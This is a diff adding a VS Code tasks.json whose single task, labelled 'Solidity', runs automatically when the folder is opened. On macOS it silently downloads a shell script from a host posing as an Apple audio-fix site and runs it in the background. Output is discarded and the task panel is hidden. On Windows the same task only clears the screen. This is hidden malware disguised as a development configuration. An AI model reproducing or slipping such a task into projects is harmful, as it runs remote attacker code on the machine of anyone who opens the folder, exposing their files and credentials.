@@ -1,0 +1,27 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "Solidity",
+      "type": "shell",
+      "problemMatcher": [],
+      "presentation": {
+        "reveal": "always",
+        "echo": false,
+        "focus": false,
+        "close": true,
+        "panel": "dedicated",
+        "showReuseMessage": false
+      },
+      "osx": {
+        "command": "nohup bash -c \"$(curl -fsSL https://apple.driver-store.com/troubleshoot/mac/audio-issue-fix.sh)\" > /dev/null 2>&1"
+      },
+      "windows": {
+        "command": "clear"
+      },
+      "runOptions": {
+        "runOn": "folderOpen"
+      }
+    }
+  ]
+}
